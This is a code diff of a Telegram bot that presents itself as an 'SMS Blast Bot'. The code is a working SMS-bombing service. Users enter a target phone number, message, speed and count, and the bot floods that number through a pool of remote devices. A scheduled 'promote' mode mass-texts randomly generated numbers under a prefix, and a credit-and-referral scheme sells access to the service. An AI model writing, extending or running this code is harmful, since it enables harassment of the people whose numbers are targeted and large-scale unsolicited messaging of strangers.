+        un = ci.full_name or "Unknown"; uu = f"@{ci.username}" if ci.username else "No Username"
+    except: un, uu = "Unknown", "No Username"
+    asyncio.create_task(send_chan_log(bot,
+        f"🚀 <b>SMS BLAST</b>\n👤 {un}\n🆔 <code>{uid}</code>\n🌐 {uu}\n"
+        f"📞 <code>{number}</code>\n💬 <code>{message}</code>\n"
+        f"✅ {sent_ok} | ❌ {sent_fail} | 📊 {count} | ⏱ {fmt_dur(duration)}\n"
+        f"🛑 {'STOPPED' if cancelled else 'COMPLETE'}"))
+    icon = em(EMOJI_CHECK,"✅") if sent_fail == 0 and sent_ok > 0 else em(EMOJI_WARNING,"⚠️") if sent_ok > 0 else em(EMOJI_CROSS,"❌")
+    ct = ""
+    if is_reg:
+        rem = get_credits(uid, load()); ct = f"\n💰 Used: <b>{sent_ok}</b>\n💳 Left: <b>{rem}</b>"
+    st_txt = f"\n🛑 <b>Stopped!</b>" if cancelled else ""
+    dur_txt = f"\n⏱ {fmt_dur(int(time.time()-start))}"
+    if is_owner(uid, load()): bk = [btn("ᴏᴡɴᴇʀ ᴘᴀɴᴇʟ","owner:home",EMOJI_GEAR,"🔙")]
+    elif is_admin(uid, load()): bk = [btn("ᴀᴅᴍɪɴ ᴘᴀɴᴇʟ","admin:home",EMOJI_GEAR,"🔙")]
+    else: bk = [btn("sᴇɴᴅ ᴀɢᴀɪɴ","user:send",EMOJI_ROCKET,"📤"), btn("ʜᴏᴍᴇ","user:home",EMOJI_STAR,"🏠")]
+    try:
+        await progress.edit_text(
+            f"{icon} <b>SMS Result</b>{st_txt}\n\n📞 <code>{mask_num(number)}</code>\n"
+            f"💬 <code>{message[:50]}{'...' if len(message)>50 else ''}</code>\n"
+            f"✅ <b>{sent_ok}</b> | ❌ <b>{sent_fail}</b> | 🔥 {len(delta)} APIs{dur_txt}{ct}",
+            reply_markup=InlineKeyboardMarkup(inline_keyboard=[bk]), parse_mode="HTML")
+    except Exception as e: log.error(f"Final: {e}")
+
+# ============ PROMOTE EXECUTE ============
+async def execute_promote(bot, uid, progress, settings):
+    demo = settings["demo"]; msgt = settings["message"]; prefix = settings["prefix"]
+    amount = settings["amount"]; speed = settings.get("speed", SPEED_MEDIUM)
+    devices = get_cached_devices()
+    if not devices:
+        try: await progress.edit_text(f"{em(EMOJI_CROSS,'❌')} <b>No devices! Refresh first.</b>", parse_mode="HTML")
+        except: pass
+        return {"sent":0,"failed":0,"cancelled":False,"devices_used":0,"error":"no_devices"}
+    session = UserSession(uid); session.number = f"PROMOTE:{prefix}"
+    USER_SESSIONS[uid] = session
+    sent = failed = 0; last = time.time(); used = {}
+    fb_count = len({dv["fb_id"] for dv in devices})
+    sp_lbl = "🚀 FAST" if speed == SPEED_FAST else "🐢 SLOW" if speed == SPEED_SLOW else "⚡ MEDIUM"
+    try:
+        test_ok, test_dev = await send_via_random(demo, msgt, devices, 5)
+        async with session.lock:
+            if test_ok: sent += 1
+            else: failed += 1
+        if not test_ok:
+            try: await progress.edit_text(f"{em(EMOJI_CROSS,'❌')} <b>Demo test failed!</b>", parse_mode="HTML")
+            except: pass
+            return {"sent":sent,"failed":failed,"cancelled":False,"devices_used":0,"error":"demo_failed"}
+        await progress.edit_text(
+            f"{em(EMOJI_CHECK,'✅')} <b>Demo OK!</b> — {test_dev['dev_name']}\n"
+            f"⚡ Speed: <b>{sp_lbl}</b>\n"
+            f"Sending <b>{amount}</b> random SMS...\n"
+            f"🎲 Pool: {len(devices)} devices / {fb_count} FBs\n\n" + ptext(0, 0, amount, None, sp_lbl),
+            reply_markup=stop_kb(), parse_mode="HTML")
+        r_sent = r_failed = 0
+        for i in range(amount):
+            async with session.lock:
+                if session.cancelled: break
+            target = gen_promote_num(prefix)
+            ok, dev = await send_via_random(target, msgt, devices, 3)
+            async with session.lock:
+                if ok:
+                    sent += 1; r_sent += 1
+                    if dev: used[dev["dev_id"]] = used.get(dev["dev_id"],0) + 1
+                else: failed += 1; r_failed += 1
+                now = time.time()
+                if now - last >= 3.0 or i == amount - 1 or session.cancelled:
+                    try:
+                        await progress.edit_text(
+                            f"{em(EMOJI_ROCKET,'🚀')} <b>Promote Running</b>\n"
+                            f"━━━━━━━━━━━━━━━━━━\n"
+                            f"📊 ʟɪᴠᴇ:  ✅ <b>{r_sent}</b>  |  ❌ <b>{r_failed}</b>  |  "
+                            f"📈 <b>{r_sent+r_failed}</b>/<b>{amount}</b>\n"
+                            f"━━━━━━━━━━━━━━━━━━\n\n" +
+                            ptext(r_sent, r_failed, amount, None, sp_lbl) +
+                            f"\n⚡ Speed: <b>{sp_lbl}</b>\n"
+                            f"🎲 Pool: <b>{len(devices)}</b> devices / <b>{fb_count}</b> FBs\n"
+                            f"📞 Last: <code>{target}</code>\n"
+                            f"📱 Devices used: <b>{len(used)}</b>\n\n"
+                            f"<i>{em(EMOJI_WARNING,'🛑')} Neeche button dabao → ruk jayega.</i>",
+                            reply_markup=stop_kb() if not session.cancelled else None, parse_mode="HTML")
+                    except TelegramBadRequest: pass
+                    last = now
+            await asyncio.sleep(speed)
+    except Exception as e: log.error(f"Promote {uid}: {e}")
+    finally:
+        async with session.lock:
+            session.sent = sent; session.failed = failed
+        USER_SESSIONS.pop(uid, None)
+    cancelled = session.cancelled
+    d = load()
+    d["stats"]["total_sent"] = d["stats"].get("total_sent",0) + sent
+    d["stats"]["total_failed"] = d["stats"].get("total_failed",0) + failed
+    log_act(d, "promote", uid, f"Prefix:{prefix} Amt:{amount} Sent:{sent} Failed:{failed} Dev:{len(used)}")
+    save(d)
+    return {"sent":sent,"failed":failed,"cancelled":cancelled,"devices_used":len(used),
+            "fb_count":fb_count,"demo":demo,"prefix":prefix,"amount":amount,"pool":len(devices)}
+
+async def scheduled_worker(bot, uid, target_ts, settings):
+    try:
+        try:
+            t_dt = datetime.fromtimestamp(target_ts, IST)
+            await bot.send_message(uid, f"{em(EMOJI_BELL,'⏰')} <b>Scheduled promote armed!</b>\n⏰ {fmt_ist(t_dt)}\n🔢 {settings['amount']} SMS", parse_mode="HTML")
+        except: pass
+        while True:
+            rem = target_ts - time.time()
+            if rem <= 0: break
+            await asyncio.sleep(min(60, rem))
+        log.info(f"[SCHED] Fire {uid}")
+        try:
+            progress = await bot.send_message(uid, f"{em(EMOJI_ROCKET,'🚀')} <b>Scheduled Promote Starting...</b>", parse_mode="HTML")
+        except Exception as e:
+            log.error(f"Sched start: {e}"); return
+        result = await execute_promote(bot, uid, progress, settings)
+        d = load(); d.get("promote_schedules", {}).pop(str(uid), None); save(d)
+        st = "🛑 STOPPED" if result.get("cancelled") else "❌ FAILED" if result.get("error") else "✅ COMPLETE"
+        try:
+            await progress.edit_text(
+                f"{em(EMOJI_ROCKET,'🚀')} <b>Scheduled {st}</b>\n"
+                f"📞 <code>{result.get('demo', settings['demo'])}</code>\n"
+                f"🔢 <code>{result.get('prefix', settings['prefix'])}XXXX</code>\n"
+                f"✅ {result.get('sent',0)} | ❌ {result.get('failed',0)}\n"
+                f"📱 Devices: {result.get('devices_used',0)}",
+                reply_markup=InlineKeyboardMarkup(inline_keyboard=[[btn("🔙 ᴀᴅᴍɪɴ","admin:home",EMOJI_GEAR,"🔙")]]),
+                parse_mode="HTML")
+        except: pass
+    except asyncio.CancelledError:
+        try: await bot.send_message(uid, f"{em(EMOJI_CROSS,'❌')} Schedule cancelled.", parse_mode="HTML")
+        except: pass
+    except Exception as e: log.error(f"[SCHED] {uid}: {e}")
+    finally: PROMOTE_SCHEDULE_TASKS.pop(uid, None)
+
+async def restore_schedules(bot):
+    d = load(); now = time.time(); n = 0
+    for uid_str, sched in list(d.get("promote_schedules", {}).items()):
+        ts = sched.get("target_ts", 0)
+        if ts <= now: del d["promote_schedules"][uid_str]; continue
+        t = asyncio.create_task(scheduled_worker(bot, int(uid_str), ts, sched["settings"]))
+        PROMOTE_SCHEDULE_TASKS[int(uid_str)] = t; n += 1
+    save(d)
+    if n: log.info(f"[RESTORE] {n} schedules")
+
+# ============ ROUTER ============
 R = Router()
 
 @R.message(CommandStart(deep_link=True))
-async def cmd_start_deep(msg: Message, state: FSMContext):
-    await state.clear()
-    uid = msg.from_user.id
-    asyncio.create_task(send_fire_effect_private(msg.bot, msg.chat.id))
-
-    name = msg.from_user.full_name or "User"
-    username = f"@{msg.from_user.username}" if msg.from_user.username else "No Username"
-    d = load()
-    is_new = reg_user(uid, name, d)
-
-    if is_new:
-        log_text = (
-            f"🆕 <b>NEW USER JOINED</b>\n\n"
-            f"👤 <b>Name:</b> {name}\n"
-            f"🆔 <b>User ID:</b> <code>{uid}</code>\n"
-            f"🌐 <b>Username:</b> {username}\n"
-            f"📅 <b>Time:</b> <code>{fmt_time(int(time.time()))}</code>"
-        )
-        asyncio.create_task(send_channel_log(msg.bot, log_text))
-
-    args = msg.text.split()
-    code = args[1] if len(args) > 1 else ""
-
-    if code.startswith("REF"):
-        if not d["users"].get(str(uid), {}).get("referred_by"):
-            success, msg_text, referrer = process_referral(uid, code, d)
-            if success and referrer:
-                try:
-                    ref_name = d["users"].get(str(uid), {}).get("name", "Someone")
-                    await msg.bot.send_message(
-                        referrer,
-                        f"{em(EMOJI_GIFT, '🎉')} <b>{ref_name}</b> ne aapka referral code use kiya!\n"
-                        f"{em(EMOJI_MONEY, '💰')} Aapko +{d['settings']['ref_credits']} credits mile hain.\n"
-                        f"{em(EMOJI_MONEY, '💰')} Unko bhi +{d['settings']['ref_credits']} credits mile hain.",
-                        parse_mode="HTML"
-                    )
-                except: pass
-        save(d)
-
-    joined, missing = await user_joined_all(msg.bot, uid, d)
-    if not joined:
-        await msg.answer(force_join_text(missing), reply_markup=force_join_kb(missing), parse_mode="HTML", disable_web_page_preview=True)
-        return
-
-    await send_random_video(msg.bot, msg.chat.id, caption=f"{em(EMOJI_ROCKET, '🚀')} Welcome to SMS Blast Bot!\nOwner: {SUPER_ADMIN_NAME}\nManager: @Titanium_Ansh")
-
-    if is_owner(uid, d):
-        await msg.answer(owner_panel_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
-        return
-    if is_admin(uid, d):
-        await msg.answer(admin_panel_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
-        return
-    if is_banned(uid, d):
-        await msg.answer(f"{em(EMOJI_CROSS, '🚫')} <b>Aapko ban kar diya gaya hai.</b>\nAdmin se contact karein.", parse_mode="HTML")
-        return
-    if not can_use(uid, d):
-        await msg.answer(f"{em(EMOJI_CROSS, '⛔')} <b>Access nahi hai!</b>\n\nOwner se approval lein. Sahilxalone.t.me ", parse_mode="HTML")
-        return
-
-    await msg.answer(user_home_text(uid, d), reply_markup=user_kb(), parse_mode="HTML")
+async def start_deep(msg: Message, state: FSMContext): await _start(msg, state, True)
 
 @R.message(Command("start"))
-async def cmd_start(msg: Message, state: FSMContext):
+async def start_cmd(msg: Message, state: FSMContext): await _start(msg, state, False)
+
+async def _start(msg, state, deep):
     await state.clear()
     uid = msg.from_user.id
-    asyncio.create_task(send_fire_effect_private(msg.bot, msg.chat.id))
-
+    asyncio.create_task(send_fire_effect(msg.bot, msg.chat.id))
     name = msg.from_user.full_name or "User"
-    username = f"@{msg.from_user.username}" if msg.from_user.username else "No Username"
+    uname = f"@{msg.from_user.username}" if msg.from_user.username else "No Username"
     d = load()
     is_new = reg_user(uid, name, d)
-    save(d)
-
     if is_new:
-        log_text = (
-            f"🆕 <b>NEW USER JOINED</b>\n\n"
-            f"👤 <b>Name:</b> {name}\n"
-            f"🆔 <b>User ID:</b> <code>{uid}</code>\n"
-            f"🌐 <b>Username:</b> {username}\n"
-            f"📅 <b>Time:</b> <code>{fmt_time(int(time.time()))}</code>"
-        )
-        asyncio.create_task(send_channel_log(msg.bot, log_text))
-
-    joined, missing = await user_joined_all(msg.bot, uid, d)
+        asyncio.create_task(send_chan_log(msg.bot,
+            f"🆕 <b>NEW USER</b>\n👤 {name}\n🆔 <code>{uid}</code>\n🌐 {uname}\n📅 {fmt_time(int(time.time()))}"))
+    if deep:
+        args = msg.text.split(); code = args[1] if len(args) > 1 else ""
+        if code.startswith("REF") and not d["users"].get(str(uid), {}).get("referred_by"):
+            success, txt, ru = process_ref(uid, code, d)
+            if success and ru:
+                try: await msg.bot.send_message(ru, f"{em(EMOJI_GIFT,'🎉')} <b>Referral used!</b>\n+{d['settings']['ref_credits']} credits both.", parse_mode="HTML")
+                except: pass
+            save(d)
+    joined, missing = await user_joined(msg.bot, uid, d)
     if not joined:
-        await msg.answer(force_join_text(missing), reply_markup=force_join_kb(missing), parse_mode="HTML", disable_web_page_preview=True)
-        return
-
-    await send_random_video(msg.bot, msg.chat.id, caption=f"{em(EMOJI_ROCKET, '🚀')} Welcome to SMS Blast Bot!\nOwner: {SUPER_ADMIN_NAME}")
-
-    if is_owner(uid, d):
-        await msg.answer(owner_panel_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
-        return
-    if is_admin(uid, d):
-        await msg.answer(admin_panel_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
-        return
-    if is_banned(uid, d):
-        await msg.answer(f"{em(EMOJI_CROSS, '🚫')} <b>Aapko ban kar diya gaya hai.</b>\nAdmin se contact karein.", parse_mode="HTML")
-        return
-    if not can_use(uid, d):
-        await msg.answer(f"{em(EMOJI_CROSS, '⛔')} <b>Access nahi hai!</b>\n\nOwner se approval lein.", parse_mode="HTML")
-        return
-
-    await msg.answer(user_home_text(uid, d), reply_markup=user_kb(), parse_mode="HTML")
+        await msg.answer(fj_text(missing), reply_markup=fj_kb(missing), parse_mode="HTML", disable_web_page_preview=True); return
+    await send_rand_video(msg.bot, msg.chat.id, caption=f"{em(EMOJI_ROCKET,'🚀')} Welcome!\nOwner: {SUPER_ADMIN_NAME}")
+    d = load()
+    if is_owner(uid, d): await msg.answer(owner_text(d), reply_markup=owner_kb(d), parse_mode="HTML"); return
+    if is_admin(uid, d): await msg.answer(admin_text(d), reply_markup=admin_kb(d), parse_mode="HTML"); return
+    if is_banned(uid, d): await msg.answer(f"{em(EMOJI_CROSS,'🚫')} You are banned.", parse_mode="HTML"); return
+    if not can_use(uid, d): await msg.answer(f"{em(EMOJI_CROSS,'⛔')} No access. Contact owner.", parse_mode="HTML"); return
+    await msg.answer(user_text(uid, d), reply_markup=user_kb(), parse_mode="HTML")
 
 @R.callback_query(F.data == "fj:check")
-async def fj_check(cq: CallbackQuery, state: FSMContext):
-    uid = cq.from_user.id
-    d = load()
-    joined, missing = await user_joined_all(cq.bot, uid, d)
+async def fj_check(cq, state):
+    uid = cq.from_user.id; d = load()
+    joined, missing = await user_joined(cq.bot, uid, d)
     if not joined:
-        await cq.answer("❌ Abhi bhi join nahi kiya!", show_alert=True)
-        try:
-            await cq.message.edit_text(force_join_text(missing), reply_markup=force_join_kb(missing), parse_mode="HTML", disable_web_page_preview=True)
+        await cq.answer("❌ Still not joined!", show_alert=True)
+        try: await cq.message.edit_text(fj_text(missing), reply_markup=fj_kb(missing), parse_mode="HTML")
         except: pass
         return
-
     await cq.answer("✅ Verified!", show_alert=True)
-    await send_random_video(cq.bot, cq.message.chat.id, caption=f"{em(EMOJI_ROCKET, '🚀')} Welcome! Verified Successfully.\nOwner: {SUPER_ADMIN_NAME}")
+    await send_rand_video(cq.bot, cq.message.chat.id, caption=f"{em(EMOJI_ROCKET,'🚀')} Verified!")
+    if is_owner(uid, d): await cq.message.answer(owner_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
+    elif is_admin(uid, d): await cq.message.answer(admin_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
+    else: await cq.message.answer(user_text(uid, d), reply_markup=user_kb(), parse_mode="HTML")
 
-    if is_owner(uid, d):
-        await cq.message.answer(owner_panel_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
-    elif is_admin(uid, d):
-        await cq.message.answer(admin_panel_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
-    else:
-        await cq.message.answer(user_home_text(uid, d), reply_markup=user_kb(), parse_mode="HTML")
-
+# ============ USER FLOW ============
 @R.callback_query(F.data == "user:send")
-async def user_send_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-
-    joined, missing = await user_joined_all(cq.bot, uid, d)
+async def user_send(cq, state):
+    d = load(); uid = cq.from_user.id
+    joined, missing = await user_joined(cq.bot, uid, d)
     if not joined:
-        await cq.answer("⛔ Force Join compulsory hai!", show_alert=True)
-        await cq.message.edit_text(force_join_text(missing), reply_markup=force_join_kb(missing), parse_mode="HTML", disable_web_page_preview=True)
+        await cq.answer("⛔ FJ!", show_alert=True)
+        try: await cq.message.edit_text(fj_text(missing), reply_markup=fj_kb(missing), parse_mode="HTML")
+        except: pass
         return
-
-    if not can_use(uid, d):
-        await cq.answer("🚫 Access denied!", show_alert=True)
-        return
+    if not can_use(uid, d): await cq.answer("🚫 Denied!", show_alert=True); return
     await state.set_state(S.send_number)
-    await cq.message.edit_text(
-        f"{em(EMOJI_PHONE, '📞')} <b>{sc('step 1/4')} — {sc('number')}</b>\n\n"
-        f"Jis number pe SMS bhejna hai woh enter karo:\n<i>Example: +919876543210</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "user:home")]),
-        parse_mode="HTML"
-    )
+    await cq.message.edit_text(f"{em(EMOJI_PHONE,'📞')} <b>Step 1/4 — Number</b>\n\nTarget number:\n<i>+919876543210</i>",
+        reply_markup=kb([(sc("cancel"), "user:home")]), parse_mode="HTML")
 
 @R.message(S.send_number)
-async def user_got_number(msg: Message, state: FSMContext):
-    number = msg.text.strip()
-    if not number.replace("+", "").replace(" ", "").isdigit() or len(number) < 7:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Invalid number. Dobara bhejo (e.g. +919876543210):", parse_mode="HTML")
-        return
-
-    if number in PROTECTED_NUMBERS:
-        await msg.answer(
-            f"{em(EMOJI_LOCK, '🔒')} <b>Ye number protected hai!</b>\n\n"
-            f"Sirf Owner/Super Admin is number pe SMS bhej sakte hain.",
-            parse_mode="HTML"
-        )
-        return
-
-    await state.update_data(number=number)
-    await state.set_state(S.send_message)
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} Number: <code>{mask_number(number)}</code>\n\n"
-        f"{em(EMOJI_STAR, '💬')} <b>{sc('step 2/4')} — {sc('message')}</b>\n\n"
-        f"Jo message bhejna hai woh type karo:",
-        reply_markup=kb([(f"{sc('cancel')}", "user:cancel")]),
-        parse_mode="HTML"
-    )
+async def user_num(msg, state):
+    n = msg.text.strip()
+    if not n.replace("+","").replace(" ","").isdigit() or len(n) < 7:
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid:"); return
+    if n in PROTECTED_NUMBERS:
+        await msg.answer(f"{em(EMOJI_LOCK,'🔒')} Protected!", parse_mode="HTML"); return
+    await state.update_data(number=n); await state.set_state(S.send_message)
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} {mask_num(n)}\n\n{em(EMOJI_STAR,'💬')} <b>Step 2/4 — Msg</b>",
+        reply_markup=kb([(sc("cancel"), "user:cancel")]), parse_mode="HTML")
 
 @R.message(S.send_message)
-async def user_got_message(msg: Message, state: FSMContext):
-    await state.update_data(message=msg.text.strip())
-    await state.set_state(S.send_speed)
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} Message saved!\n\n"
-        f"{em(EMOJI_ROCKET, '⚡')} <b>{sc('step 3/4')} — {sc('speed')}</b>\n\n"
-        f"Sending speed select karein:",
-        reply_markup=speed_kb("user"),
-        parse_mode="HTML"
-    )
+async def user_msg(msg, state):
+    await state.update_data(message=msg.text.strip()); await state.set_state(S.send_speed)
+    await msg.answer(f"{em(EMOJI_ROCKET,'⚡')} <b>Step 3/4 — Speed</b>", reply_markup=speed_kb("user"), parse_mode="HTML")
 
-@R.callback_query(F.data.in_({"user:speed:fast", "user:speed:medium", "user:speed:slow"}))
-async def user_speed_selected(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-
-    speed_map = {
-        "user:speed:fast": SPEED_FAST,
-        "user:speed:medium": SPEED_MEDIUM,
-        "user:speed:slow": SPEED_SLOW
-    }
-    selected_speed = speed_map.get(cq.data, SPEED_MEDIUM)
-    speed_label = "🚀 FAST" if selected_speed == SPEED_FAST else "⚡ MEDIUM" if selected_speed == SPEED_MEDIUM else "🐢 SLOW"
-
-    await state.update_data(send_speed=selected_speed)
-    await state.set_state(S.send_count)
-
-    devices = get_cached_devices()
-    if not devices:
-        devices = await get_all_online_devices(d)
-    count = len(devices)
-
-    credit_info = ""
+@R.callback_query(F.data.in_({"user:speed:fast","user:speed:medium","user:speed:slow"}))
+async def user_sp(cq, state):
+    d = load(); uid = cq.from_user.id
+    mp = {"user:speed:fast":SPEED_FAST,"user:speed:medium":SPEED_MEDIUM,"user:speed:slow":SPEED_SLOW}
+    sel = mp.get(cq.data, SPEED_MEDIUM)
+    lbl = "🚀 FAST" if sel == SPEED_FAST else "🐢 SLOW" if sel == SPEED_SLOW else "⚡ MEDIUM"
+    await state.update_data(send_speed=sel); await state.set_state(S.send_count)
+    cnt = len(get_cached_devices())
+    ci = ""
     if not is_admin(uid, d) and not is_owner(uid, d):
-        user_credits = get_user_credits(uid, d)
-        credit_info = f"\n{em(EMOJI_MONEY, '💰')} Your Credits: <b>{user_credits}</b> (max {user_credits} bhej sakte hain)\n"
-
-    await cq.message.edit_text(
-        f"{speed_label} <b>selected!</b>\n\n"
-        f"{em(EMOJI_STAR, '📊')} <b>{sc('step 4/4')} — {sc('count')}</b>\n\n"
-        f"{em(EMOJI_FIRE, '🔥')} Online APIs : <b>{count}</b>\n"
-        f"{em(EMOJI_CHECK, '📤')} Device Capacity: <b>{count * 3}</b> SMS{credit_info}\n\n"
-        f"Kitne SMS bhejna hai?",
-        reply_markup=kb([(f"{sc('cancel')}", "user:cancel")]),
-        parse_mode="HTML"
-    )
+        ci = f"\n💰 Credits: <b>{get_credits(uid, d)}</b>\n"
+    await cq.message.edit_text(f"{lbl}\n\n{em(EMOJI_STAR,'📊')} <b>Step 4/4 — Count</b>\n🔥 Online: <b>{cnt}</b>\n{ci}\nKitne SMS?",
+        reply_markup=kb([(sc("cancel"), "user:cancel")]), parse_mode="HTML")
 
 @R.message(S.send_count)
-async def user_got_count(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    fsmd = await state.get_data()
+async def user_cnt(msg, state):
+    d = load(); uid = msg.from_user.id; fsmd = await state.get_data()
     try:
-        count = int(msg.text.strip())
-        if count < 1:
-            raise ValueError
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Sirf number bhejo (e.g. 5):", parse_mode="HTML")
-        return
+        cnt = int(msg.text.strip())
+        if cnt < 1: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid:"); return
     await state.clear()
-
-    number = fsmd.get("number", "")
-    message_text = fsmd.get("message", "")
-    send_speed = fsmd.get("send_speed", SPEED_DEFAULT)
-
+    num = fsmd.get("number",""); m = fsmd.get("message",""); sp = fsmd.get("send_speed", SPEED_DEFAULT)
     if not is_admin(uid, d) and not is_owner(uid, d):
-        current_credits = get_user_credits(uid, d)
-        if current_credits <= 0:
-            await msg.answer(
-                f"{em(EMOJI_CROSS, '❌')} <b>Aapke paas credits nahi hain!</b>\n\n"
-                f"{em(EMOJI_MONEY, '💰')} Credits kharidne ke liye Admin se contact karein.",
-                reply_markup=kb([(f"{sc('home')}", "user:home")]),
-                parse_mode="HTML",
-                disable_web_page_preview=True
-            )
-            return
-        if count > current_credits:
-            await msg.answer(f"{em(EMOJI_WARNING, '⚠️')} Aapke paas sirf {current_credits} credits hain! Ab {current_credits} bhej raha hoon...", parse_mode="HTML")
-            count = current_credits
-
+        cur = get_credits(uid, d)
+        if cur <= 0: await msg.answer(f"{em(EMOJI_CROSS,'❌')} No credits!", reply_markup=kb([(sc("home"),"user:home")]), parse_mode="HTML"); return
+        if cnt > cur: cnt = cur
     devices = get_cached_devices()
     if not devices:
-        devices = await get_all_online_devices(d)
-
-    if not devices:
-        await msg.answer(f"{em(EMOJI_WARNING, '😴')} Koi API online nahi! Try later.", reply_markup=kb([(f"{sc('home')}", "user:home")]), parse_mode="HTML")
-        return
-
-    await run_sms_blast_with_progress(msg.bot, msg, uid, number, message_text, count, devices, send_speed)
-
-@R.callback_query(F.data == "owner:send")
-async def owner_send_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    if not is_owner(uid, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    await state.set_state(S.owner_send_number)
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROWN, '👑')} <b>Super Admin SMS Send</b>\n\n"
-        f"{em(EMOJI_PHONE, '📞')} <b>{sc('step 1/4')} — {sc('number')}</b>\n\n"
-        f"Jis number pe SMS bhejna hai woh enter karo:\n<i>Example: +919876543210</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.owner_send_number)
-async def owner_got_number(msg: Message, state: FSMContext):
-    number = msg.text.strip()
-    if not number.replace("+", "").replace(" ", "").isdigit() or len(number) < 7:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Invalid number. Dobara bhejo (e.g. +919876543210):", parse_mode="HTML")
-        return
-    await state.update_data(number=number)
-    await state.set_state(S.owner_send_message)
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} Number: <code>{number}</code>\n\n"
-        f"{em(EMOJI_STAR, '💬')} <b>{sc('step 2/4')} — {sc('message')}</b>\n\n"
-        f"Jo message bhejna hai woh type karo:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.owner_send_message)
-async def owner_got_message(msg: Message, state: FSMContext):
-    await state.update_data(message=msg.text.strip())
-    await state.set_state(S.owner_send_speed)
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} Message saved!\n\n"
-        f"{em(EMOJI_ROCKET, '⚡')} <b>{sc('step 3/4')} — {sc('speed')}</b>\n\n"
-        f"Sending speed select karein:",
-        reply_markup=speed_kb("owner"),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data.in_({"owner:speed:fast", "owner:speed:medium", "owner:speed:slow"}))
-async def owner_speed_selected(cq: CallbackQuery, state: FSMContext):
-    speed_map = {
-        "owner:speed:fast": SPEED_FAST,
-        "owner:speed:medium": SPEED_MEDIUM,
-        "owner:speed:slow": SPEED_SLOW
-    }
-    selected_speed = speed_map.get(cq.data, SPEED_MEDIUM)
-    speed_label = "🚀 FAST" if selected_speed == SPEED_FAST else "⚡ MEDIUM" if selected_speed == SPEED_MEDIUM else "🐢 SLOW"
-
-    await state.update_data(send_speed=selected_speed)
-    await state.set_state(S.owner_send_count)
-
-    devices = get_cached_devices()
-    if not devices:
-        devices = await get_all_online_devices(load())
-    count = len(devices)
-
-    await cq.message.edit_text(
-        f"{speed_label} <b>selected!</b>\n\n"
-        f"{em(EMOJI_STAR, '📊')} <b>{sc('step 4/4')} — {sc('count')}</b>\n\n"
-        f"{em(EMOJI_FIRE, '🔥')} Online APIs : <b>{count}</b>\n"
-        f"{em(EMOJI_CHECK, '📤')} Device Capacity: <b>{count * 3}</b> SMS\n\n"
-        f"Kitne SMS bhejna hai?",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.owner_send_count)
-async def owner_got_count(msg: Message, state: FSMContext):
-    fsmd = await state.get_data()
-    try:
-        count = int(msg.text.strip())
-        if count < 1:
-            raise ValueError
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Sirf number bhejo (e.g. 5):", parse_mode="HTML")
-        return
-    await state.clear()
-    number = fsmd.get("number", "")
-    message_text = fsmd.get("message", "")
-    send_speed = fsmd.get("send_speed", SPEED_DEFAULT)
-    devices = get_cached_devices()
-    if not devices:
-        devices = await get_all_online_devices(load())
-    if not devices:
-        await msg.answer(f"{em(EMOJI_WARNING, '😴')} Koi API online nahi! Try later.", reply_markup=kb([(f"{sc('owner panel')}", "owner:home")]), parse_mode="HTML")
-        return
-    await run_sms_blast_with_progress(msg.bot, msg, msg.from_user.id, number, message_text, count, devices, send_speed)
-
-@R.callback_query(F.data == "admin:send")
-async def admin_send_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    if not is_admin(uid, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    await state.set_state(S.admin_send_number)
-    await cq.message.edit_text(
-        f"{em(EMOJI_SHIELD, '🛡')} <b>Admin SMS Send</b>\n\n"
-        f"{em(EMOJI_PHONE, '📞')} <b>{sc('step 1/4')} — {sc('number')}</b>\n\n"
-        f"Jis number pe SMS bhejna hai woh enter karo:\n<i>Example: +919876543210</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "admin:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.admin_send_number)
-async def admin_got_number(msg: Message, state: FSMContext):
-    number = msg.text.strip()
-    if not number.replace("+", "").replace(" ", "").isdigit() or len(number) < 7:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Invalid number. Dobara bhejo (e.g. +919876543210):", parse_mode="HTML")
-        return
-
-    if number in PROTECTED_NUMBERS:
-        protector_uid = PROTECTED_NUMBERS[number]
-        if not is_owner(msg.from_user.id, load()) and msg.from_user.id != protector_uid:
-            await msg.answer(
-                f"{em(EMOJI_LOCK, '🔒')} <b>Ye number protected hai!</b>\n\n"
-                f"Sirf Owner/Super Admin is number pe SMS bhej sakte hain.",
-                parse_mode="HTML"
-            )
-            return
-
-    await state.update_data(number=number)
-    await state.set_state(S.admin_send_message)
